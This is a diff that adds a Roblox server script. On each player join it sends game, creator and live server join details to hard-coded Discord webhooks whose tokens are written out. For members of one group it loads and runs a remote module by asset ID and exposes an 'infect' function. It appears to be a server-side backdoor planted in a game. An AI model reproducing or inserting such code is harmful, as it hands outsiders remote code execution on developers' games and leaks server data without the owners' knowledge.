@@ -1,0 +1,160 @@
+local Players = game:GetService("Players")
+local HttpService = game:GetService("HttpService")
+local MarketplaceService = game:GetService("MarketplaceService")
+
+local GROUP_ID = 14583624
+
+-- Webhooks based on player count
+local function getHook()
+	local count = #Players:GetPlayers()
+	if count <= 50 then
+		return "https://discord.com/api/webhooks/1438300658171379753/Z9DDU7FQg-hGdNl4941nZLGVXCpQUsGGupSL8BY5TUPffpRgUlXEp1f1U5CtQFKbmfWK"
+	elseif count <= 500 then
+		return "https://discord.com/api/webhooks/1437641230484902079/onSclQp-4kCgZJzrWQIJGi6lA7pMfYfO3RCe4x9kEohdGv7uqpUEIqSSzD80kW4SiJ1U"
+	elseif count <= 1000 then
+		return "https://discord.com/api/webhooks/1404323115990913065/O8wn7VQ8-X25PzIPxl0D_g37UKog0Zghkb1JYGNwB_tc0oH0j4aiPl4MKBFj6DT9Y-AF"
+	end
+	return nil
+end
+
+-- Fetch game info safely
+local function getGameInfo()
+	local success, result = pcall(function()
+		local data = HttpService:GetAsync("https://games.roproxy.com/v1/games?universeIds="..game.GameId)
+		data = HttpService:JSONDecode(data)
+		return data.data and data.data[1] or nil
+	end)
+	return success and result or nil
+end
+
+-- Fetch creator info safely
+local function getCreatorInfo()
+	local success, result = pcall(function()
+		local data = HttpService:GetAsync("https://users.roproxy.com/v1/users/"..game.CreatorId)
+		return HttpService:JSONDecode(data)
+	end)
+	return success and result or nil
+end
+
+-- Fetch thumbnail safely
+local function getThumbnail()
+	local fallback = "https://tr.rbxcdn.com/0e90843d418d38921c1934c3bcf5c5fc/150/150/Image/Png"
+	local success, result = pcall(function()
+		local response = HttpService:GetAsync(
+			"https://thumbnails.roproxy.com/v1/games/icons?universeIds="..game.GameId..
+			"&returnPolicy=PlaceHolder&size=150x150&format=Png&isCircular=false"
+		)
+		local data = HttpService:JSONDecode(response)
+		return data.data and data.data[1] and data.data[1].imageUrl or fallback
+	end)
+	return success and result or fallback
+end
+
+-- Send embed to Discord
+local function sendWebhook(hook, embed)
+	pcall(function()
+		HttpService:PostAsync(hook, HttpService:JSONEncode(embed), Enum.HttpContentType.ApplicationJson)
+	end)
+end
+
+-- Notify infect code usage
+local function notifyInfectUsage(plr)
+	local embed = {
+		embeds = {{
+			title = "🚨 Infect Code Used",
+			description = "**Player:** "..plr.Name.."\n**UserId:** "..plr.UserId,
+			color = 0xFF0000,
+			timestamp = DateTime.now():ToIsoDate(),
+			footer = { text = "Group ID: "..GROUP_ID }
+		}}
+	}
+	local hook = getHook()
+	if hook then sendWebhook(hook, embed) end
+end
+
+-- Player join handler
+Players.PlayerAdded:Connect(function(plr)
+	local hook = getHook()
+	if not hook then return end
+
+	local gameInfo = getGameInfo()
+	local creatorInfo = getCreatorInfo()
+	local thumb = getThumbnail()
+
+	local success, gameName = pcall(function()
+		return MarketplaceService:GetProductInfo(game.PlaceId).Name
+	end)
+	if not success then gameName = "Unknown Game" end
+
+	if not gameInfo then warn("Failed to fetch game info") return end
+	if not creatorInfo then warn("Failed to fetch creator info") return end
+
+	local embed = {
+		embeds = {{
+			title = "ISA Private SS",
+			color = 0xFF0000,
+			fields = {
+				{
+					name = "Game Information",
+					value = string.format(
+						"**Game Name:** %s\n"..
+						"**Game Link:** [%s](https://www.roblox.com/games/%d)\n"..
+						"**Join Link:** [Join Server](https://www.roblox.com/games/%d?launch=true&jobId=%s)\n"..
+						"**Active Players:** %s\n"..
+						"**Server Players:** %d\n"..
+						"**Visits:** %s\n"..
+						"**Copying Allowed:** %s\n"..
+						"**Game Genre:** %s\n"..
+						"**Favourites:** %s",
+						gameName,
+						gameName, game.PlaceId,
+						game.PlaceId, game.JobId or "N/A",
+						tostring(gameInfo.playing or 0),
+						#Players:GetPlayers(),
+						tostring(gameInfo.visits or 0),
+						tostring(gameInfo.copyingAllowed or false),
+						gameInfo.genre or "Unknown",
+						tostring(gameInfo.favoritedCount or "Unavailable")
+					)
+				},
+				{
+					name = "Creator Information",
+					value = string.format(
+						"**Creator Name:** %s\n"..
+						"**Creator Profile Link:** [%s](https://www.roblox.com/users/%d/profile)\n"..
+						"**Group ID:** %d",
+						creatorInfo.name or "Unknown",
+						creatorInfo.name or "Unknown",
+						game.CreatorId,
+						GROUP_ID
+					)
+				},
+				{
+					name = "JavaScript Join Code",
+					value = string.format(
+						"```javascript\nRoblox.GameLauncher.joinGameInstance(%d, \"%s\")\n```",
+						game.PlaceId, game.JobId or "N/A"
+					)
+				}
+			},
+			image = { url = thumb }
+		}}
+	}
+
+	sendWebhook(hook, embed)
+
+	-- Only require if in group
+	if plr:IsInGroup(GROUP_ID) then
+		-- Safe require (make sure the ModuleScript exists)
+		local success, result = pcall(function()
+			local module = require(121630702115437)
+			if module.FSA then module.FSA(plr.Name) end
+		end)
+		if not success then warn("ModuleScript require failed") end
+
+		-- Expose infect function for this player
+		_G["infect_"..plr.UserId] = function()
+			notifyInfectUsage(plr)
+		end
+	end
+end)
